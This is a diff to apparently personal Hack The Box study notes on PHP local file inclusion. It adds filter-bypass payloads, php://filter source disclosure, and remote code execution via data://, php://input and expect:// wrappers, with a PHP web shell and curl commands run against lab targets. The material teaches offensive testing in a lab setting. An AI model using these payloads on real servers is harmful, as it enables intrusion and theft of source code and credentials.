@@ -15,6 +15,22 @@
 - Filename Prefix
 - Appended Extensions
 - Second-Order Attacks
+### 🟡 Chapter 3: Basic Bypasses
+- Non-Recursive Path Traversal Filters
+- Encoding
+- Approved Paths
+- Appended Extension
+- Path Truncation
+- Null Bytes
+### 🟢 Chapter 4: PHP Filters
+- Input Filters
+- Fuzzing for PHP Files
+- Standard PHP Inclusion
+- Source Code Disclosure
+### 🔵 Chapter 5: PHP Wrappers (RCE)
+- Data Wrapper
+- Input Wrapper
+- Expect Wrapper
 
 ---
 
@@ -162,7 +178,7 @@ A web app lets users switch language (English/Spanish). Selecting Spanish sets a
 <tr><td>
 
 ```
-http://SERVER_IP:PORT/index.php?language=es.php
+http://<TARGET_IP>:<PORT>/index.php?language=es.php
 ```
 
 </td></tr>
@@ -175,7 +191,7 @@ If the app is including a file into the page, the parameter can be swapped to re
 <tr><td>
 
 ```
-http://SERVER_IP:PORT/index.php?language=/etc/passwd
+http://<TARGET_IP>:<PORT>/index.php?language=/etc/passwd
 ```
 
 </td></tr>
@@ -205,7 +221,7 @@ include("./languages/" . $_GET['language']);
 <tr><td>
 
 ```
-http://SERVER_IP:PORT/index.php?language=../../../../etc/passwd
+http://<TARGET_IP>:<PORT>/index.php?language=../../../../etc/passwd
 ```
 
 </td></tr>
@@ -235,7 +251,7 @@ include("lang_" . $_GET['language']);
 <tr><td>
 
 ```
-http://SERVER_IP:PORT/index.php?language=/../../../etc/passwd
+http://<TARGET_IP>:<PORT>/index.php?language=/../../../etc/passwd
 ```
 
 </td></tr>
@@ -283,7 +299,7 @@ Reading `/etc/passwd` via path traversal against the lab target:
 <tr><td>
 
 ```
-http://SERVER_IP:PORT/index.php?language=../../../../../../../../etc/passwd
+http://<TARGET_IP>:<PORT>/index.php?language=../../../../../../../../etc/passwd
 ```
 
 </td></tr>
@@ -325,14 +341,14 @@ Reading the target flag file (full path `/usr/share/flags/flag.txt`) — note th
 <tr><td>
 
 ```
-http://SERVER_IP:PORT/index.php?language=../../../../../../../../usr/share/flags/flag.txt
+http://<TARGET_IP>:<PORT>/index.php?language=../../../../../../../../usr/share/flags/flag.txt
 ```
 
 </td></tr>
 </table>
 
 ```
-HTB{n3v3r_tru$t_u$3r_!nput}
+HTB{...}
 ```
 
 </details>
@@ -392,3 +408,635 @@ ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt \
 
 </details>
 
+<details>
+<summary><h2>🟡 Basic Bypasses</h2></summary>
+
+Web applications may apply protections against file inclusion, so normal LFI payloads may fail. Unless the app is properly secured against malicious input, these protections can often be bypassed.
+
+<details>
+<summary><h3>Non-Recursive Path Traversal Filters</h3></summary>
+
+A basic filter is a **search-and-replace** that deletes `../` substrings to block path traversal:
+
+```php
+$language = str_replace('../', '', $_GET['language']);
+```
+
+Against this, `../../../../etc/passwd` has every `../` stripped → final path `./languages/etc/passwd` (fails). But the filter is **not recursive**: it runs once on the input and never re-checks the output. Feeding `....//`, the inner `../` is removed and the leftover collapses back to `../`:
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://<TARGET_IP>:<PORT>/index.php?language=....//....//....//....//etc/passwd
+```
+
+</td></tr>
+</table>
+
+> After filtering, `....//` → `../`, restoring the traversal and reading `/etc/passwd`.
+
+Other equivalent recursive payloads:
+
+| Payload | Note |
+|---|---|
+| `....//` | removes inner `../`, leaves `../` |
+| `..././` | same collapse effect |
+| `....\/` | escape the forward slash |
+| `....////` | extra forward slashes |
+
+</details>
+
+<details>
+<summary><h3>Encoding</h3></summary>
+
+Some filters block LFI characters like `.` or `/`. **URL encoding** the input may slip past the filter while still decoding back to the traversal string inside the vulnerable function. Core PHP filters on **≤ 5.3.4** were specifically vulnerable; custom filters on newer versions may still fall to this.
+
+`../` URL-encoded becomes `%2e%2e%2f`:
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://<TARGET_IP>:<PORT>/index.php?language=%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%65%74%63%2f%70%61%73%73%77%64
+```
+
+</td></tr>
+</table>
+
+> **Note:** Encode **all** characters, dots included. Some encoders skip dots (treated as part of the URL scheme) — use Burp Decoder (`Encode as → URL`) to force full encoding.
+
+> **Double encoding** the string again may bypass other filter types. See the **Command Injections** module for more blacklisted-character bypasses — the same techniques apply to LFI.
+
+</details>
+
+<details>
+<summary><h3>Approved Paths</h3></summary>
+
+Some apps use a **regex** to force the included file to sit under a specific directory:
+
+```php
+if(preg_match('/^\.\/languages\/.+$/', $_GET['language'])) {
+    include($_GET['language']);
+} else {
+    echo 'Illegal path specified!';
+}
+```
+
+Find the approved path by inspecting the requests the existing forms send, or by fuzzing web directories under the same path. Bypass by **starting the payload with the approved path**, then traversing out with `../`:
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://<TARGET_IP>:<PORT>/index.php?language=./languages/../../../../etc/passwd
+```
+
+</td></tr>
+</table>
+
+> This may be combined with earlier filters — prefix the approved path, then URL-encode or use a recursive payload.
+
+> **Note:** All techniques so far work with any LFI vulnerability, regardless of the back-end language or framework.
+
+</details>
+
+<details>
+<summary><h3>Appended Extension</h3></summary>
+
+When the app appends an extension (e.g. `.php`) to force the expected file type, **modern PHP cannot bypass it** — you are restricted to reading files of that extension (still useful for reading source code, covered next).
+
+The two legacy techniques below (**Path Truncation**, **Null Bytes**) are obsolete on modern PHP and only work on **older servers (< 5.3 / 5.4)**, but may be the only bypass on legacy targets.
+
+</details>
+
+<details>
+<summary><h3>Path Truncation</h3></summary>
+
+**PHP < 5.3/5.4.** Defined strings had a max length of **4096 characters** (32-bit limitation); anything beyond was truncated. PHP also stripped trailing slashes and single dots from paths. Combined behaviors:
+
+| Behavior | Effect |
+|---|---|
+| String > 4096 chars | truncated — appended `.php` is cut off |
+| Trailing `/.` | removed → `/etc/passwd/.` = `/etc/passwd` |
+| Multiple slashes | collapsed → `////etc/passwd` = `/etc/passwd` |
+| Mid-path `/./` | ignored → `/etc/./passwd` = `/etc/passwd` |
+
+Build a very long valid path so the appended `.php` falls past the 4096-char limit. Must **start with a non-existing directory**:
+
+```
+?language=non_existing_directory/../../../etc/passwd/./././././ [REPEATED ~2048 times]
+```
+
+Automate the string generation:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+echo -n "non_existing_directory/../../../etc/passwd/" && for i in {1..2048}; do echo -n "./"; done
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```bash
+non_existing_directory/../../../etc/passwd/./././<SNIP>././././
+```
+
+</td></tr>
+</table>
+
+> Adding more `../` still lands in root, but then the full length must be calculated so only `.php` is truncated and not `/etc/passwd`. The `./` repetition method is easier.
+
+</details>
+
+<details>
+<summary><h3>Null Bytes</h3></summary>
+
+**PHP < 5.5** was vulnerable to **null byte injection**: a null byte (`%00`) terminates the string, so anything after it is ignored. This mirrors how strings are null-terminated in low-level memory (Assembly/C/C++).
+
+End the payload with `%00` so the appended `.php` is discarded:
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://<TARGET_IP>:<PORT>/index.php?language=/etc/passwd%00
+```
+
+</td></tr>
+</table>
+
+> Final path becomes `/etc/passwd%00.php` → truncated at the null byte → `/etc/passwd`, bypassing the appended extension.
+
+</details>
+
+</details>
+
+<details>
+<summary><h2>🟢 PHP Filters</h2></summary>
+
+PHP web applications (including frameworks like Laravel or Symfony) expose **PHP Wrappers** that access different I/O streams at the application level (standard input/output, file descriptors, memory streams). As penetration testers, we can abuse these wrappers through an LFI to **read PHP source code** or even **execute system commands** — useful for LFI and also for other attacks like XXE.
+
+This chapter covers basic **PHP filters** to read PHP source code; wrappers for remote code execution are covered next.
+
+<details>
+<summary><h3>Input Filters</h3></summary>
+
+PHP filters transform stream data while a stream is being read. The filter wrapper is accessed via the `php://filter/` scheme. Key parameters:
+
+| Parameter | Role |
+|---|---|
+| `resource` | **Required** — the stream to filter (e.g. a local file) |
+| `read` | the filter to apply on the resource |
+
+Four filter families exist — **String**, **Conversion**, **Compression**, **Encryption**. The one useful for LFI is `convert.base64-encode` (a **Conversion** filter): it base64-encodes the target so it is returned as data instead of being executed/rendered.
+
+</details>
+
+<details>
+<summary><h3>Fuzzing for PHP Files</h3></summary>
+
+First, enumerate available PHP pages with a tool like `ffuf` or `gobuster`:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+ffuf -w /opt/useful/seclists/Discovery/Web-Content/directory-list-2.3-small.txt:FUZZ \
+  -u http://<TARGET_IP>:<PORT>/FUZZ.php
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+index     [Status: 200, Size: 2652, Words: 690, Lines: 64]
+config    [Status: 302, Size: 0, Words: 1, Lines: 1]
+```
+
+</td></tr>
+</table>
+
+> **Tip:** With LFI access we are **not restricted to HTTP 200** — scan for all codes (`301`, `302`, `403` …); their source code is still readable.
+
+> After reading a file, scan it for other referenced PHP files and read those too, until most of the source is mapped. Starting from `index.php` works, but fuzzing may reveal files not referenced anywhere.
+
+</details>
+
+<details>
+<summary><h3>Standard PHP Inclusion</h3></summary>
+
+Including a `.php` file through LFI **executes** it and renders it as HTML, instead of showing its source. Including `config.php` (extension appended by the app):
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://<TARGET_IP>:<PORT>/index.php?language=config
+```
+
+</td></tr>
+</table>
+
+> Result is **empty** — `config.php` only sets up configuration and renders no HTML.
+
+Executing included PHP is useful in some cases (e.g. reaching local PHP pages via SSRF), but usually the **source code** is the target, as it reveals credentials, keys, and references. This is especially important with **appended `.php` extensions**, where inclusion is restricted to PHP files — the `base64` filter returns the encoded source instead of executing it.
+
+> **Note:** The same applies to non-PHP languages, **as long as the vulnerable function executes files**. If it only reads, the source is returned directly with no filter needed — see the functions table in Chapter 1.
+
+</details>
+
+<details>
+<summary><h3>Source Code Disclosure</h3></summary>
+
+Read a PHP file's source with `convert.base64-encode` on `read` and the target on `resource`:
+
+<table width="100%">
+<tr><td> 🎯 <b>Payload</b> </td></tr>
+<tr><td>
+
+```
+php://filter/read=convert.base64-encode/resource=config
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://<TARGET_IP>:<PORT>/index.php?language=php://filter/read=convert.base64-encode/resource=config
+```
+
+</td></tr>
+</table>
+
+> **Note:** Leave the resource file **at the end** — the `.php` extension is appended automatically, making the resource `config.php`.
+
+Unlike plain LFI (empty result), the filter returns an encoded string. Decode it to get the source:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+echo 'PD9waHAK...SNIP...KICB9Ciov' | base64 -d
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```php
+...SNIP...
+if ($_SERVER['REQUEST_METHOD'] == 'GET' && realpath(__FILE__) == realpath($_SERVER['SCRIPT_FILENAME'])) {
+  header('HTTP/1.0 403 Forbidden', TRUE, 403);
+  die(header('location: /index.php'));
+}
+...SNIP...
+```
+
+</td></tr>
+</table>
+
+> **Tip:** Copy the **entire** base64 string or it won't fully decode — view the page source to grab all of it.
+
+Now investigate the source for credentials/DB keys and identify further PHP references to disclose.
+
+<details>
+<summary><h4>Lab — Reading php.ini via base64 filter</h4></summary>
+
+Real-world example reading the PHP config file (`php.ini`) through the base64 filter:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+curl "http://<TARGET_IP>:<PORT>/index.php?language=php://filter/read=convert.base64-encode/resource=../../../../etc/php/7.4/apache2/php.ini"
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```html
+<!-- ...the base64 blob is embedded inside the page's History/CONTAINERS div... -->
+W1BIUF0KCjs7Ozs7Ozs7Ozs7Ozs7Ozs7OzsKOyBBYm91dCBwaHAuaW5pICAgOwo7...SNIP...
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+echo 'W1BIUF0KCjs7...SNIP...' | base64 -d
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```ini
+[PHP]
+...SNIP...
+extension=expect
+```
+
+</td></tr>
+</table>
+
+> The decoded `php.ini` reveals enabled extensions — e.g. `extension=expect` indicates the **`expect://`** wrapper is available, which enables command execution (covered in the next chapter).
+
+</details>
+
+</details>
+
+</details>
+
+<details>
+<summary><h2>🔵 PHP Wrappers (RCE)</h2></summary>
+
+Beyond disclosing files, file inclusion can be used to **execute code** on the back-end and gain control of the server.
+
+The method depends on the back-end language/framework and the vulnerable function's capabilities. Two broad approaches:
+
+| Approach | How |
+|---|---|
+| **Indirect (enumeration)** | Harvest credentials (e.g. a DB password in `config.php` reused as a user password) or SSH private keys (`~/.ssh/id_rsa` with loose read perms) → log in via SSH |
+| **Direct (wrappers)** | Abuse the vulnerable function itself for RCE, with no reliance on enumerated data — covered below with PHP wrappers |
+
+The three most common PHP wrappers for direct command execution through LFI are **`data://`**, **`php://input`**, and **`expect://`**.
+
+<details>
+<summary><h3>Data Wrapper</h3></summary>
+
+The `data://` wrapper includes external data, **including PHP code**. It is only available when **`allow_url_include = On`** in the PHP configuration.
+
+**1. Confirm `allow_url_include`** — read `php.ini` through the LFI (base64-encoded, via cURL to capture the long output) and grep the decoded result:
+
+> Config path: `/etc/php/X.Y/apache2/php.ini` (Apache) or `/etc/php/X.Y/fpm/php.ini` (Nginx). Try the latest PHP version first, then earlier ones.
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+curl "http://<TARGET_IP>:<PORT>/index.php?language=php://filter/read=convert.base64-encode/resource=../../../../etc/php/7.4/apache2/php.ini" \
+  | grep -oP '(?<=Containers</h2>).*' # grab the base64 blob
+echo 'W1BIUF0KCjs7...SNIP...4KO2ZmaS5wcmVsb2FkPQo=' | base64 -d | grep allow_url_include
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+allow_url_include = On
+```
+
+</td></tr>
+</table>
+
+> `allow_url_include` is **not enabled by default**, but required for the `data://` and `php://input` wrappers and for any RFI attack. Some apps (certain WordPress plugins/themes) need it, so it is not uncommon to find it on.
+
+**2. RCE** — base64-encode a web shell, URL-encode it, and pass it via `data://text/plain;base64,`, with the command in `&cmd=`:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+echo '<?php system($_GET["cmd"]); ?>' | base64
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+PD9waHAgc3lzdGVtKCRfR0VUWyJjbWQiXSk7ID8+Cg==
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
+
+```
+http://<TARGET_IP>:<PORT>/index.php?language=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWyJjbWQiXSk7ID8%2BCg%3D%3D&cmd=id
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+curl -s 'http://<TARGET_IP>:<PORT>/index.php?language=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWyJjbWQiXSk7ID8%2BCg%3D%3D&cmd=id' | grep uid
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+</td></tr>
+</table>
+
+</details>
+
+<details>
+<summary><h3>Input Wrapper</h3></summary>
+
+The `php://input` wrapper also includes external input and executes PHP code, but the payload is sent as the **POST request body** — so the vulnerable parameter must accept **POST**. It also depends on `allow_url_include`.
+
+Send the web shell as POST data; pass the command as a GET parameter:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+curl -s -X POST --data '<?php system($_GET["cmd"]); ?>' "http://<TARGET_IP>:<PORT>/index.php?language=php://input&cmd=id" | grep uid
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+</td></tr>
+</table>
+
+> **Note:** Passing the command via GET needs the vulnerable function to accept GET too (i.e. `$_REQUEST`). If it is POST-only, hardcode the command in the payload instead of a dynamic shell — e.g. `<?php system('id'); ?>`.
+
+</details>
+
+<details>
+<summary><h3>Expect Wrapper</h3></summary>
+
+The `expect://` wrapper runs commands **directly** through URL streams — no web shell needed, as it is designed for command execution. It is an **external** extension that must be installed/enabled on the back-end (some apps rely on it).
+
+Check it is loaded the same way as `allow_url_include`, grepping the decoded `php.ini` for `expect`:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+echo 'W1BIUF0KCjs7...SNIP...4KO2ZmaS5wcmVsb2FkPQo=' | base64 -d | grep expect
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+extension=expect
+```
+
+</td></tr>
+</table>
+
+> `extension=expect` means the server is **configured to attempt** to load `expect` — it does not guarantee it is functional at runtime. Confirm by actually executing a command:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+curl -s "http://<TARGET_IP>:<PORT>/index.php?language=expect://id" | grep uid
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+</td></tr>
+</table>
+
+> The `phar` and `zip` wrappers (for apps with file uploads) are covered in upcoming chapters. The `expect` module is also used with XXE in the **Web Attacks** module.
+
+</details>
+
+<details>
+<summary><h3>Lab — RCE via php://input to flag</h3></summary>
+
+Real capture: POST a web shell through `php://input`, list `/` to find the flag file, then read it.
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+curl -s -X POST "http://<TARGET_IP>:<PORT>/index.php?language=php://input" \
+  --data "<?php system('ls -la /'); ?>"
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+total 4
+drwxr-xr-x.    1 root root  39 Dec 14 16:46 .
+-rw-r--r--.    1 root root  32 Mar 24  2022 37809e2f8952f06139011994726d9ef1.txt
+...SNIP...
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+curl -s -X POST "http://<TARGET_IP>:<PORT>/index.php?language=php://input" \
+  --data "<?php system('cat /37809e2f8952f06139011994726d9ef1.txt'); ?>"
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+```
+HTB{...}
+```
+
+</td></tr>
+</table>
+
+</details>
+
+</details>
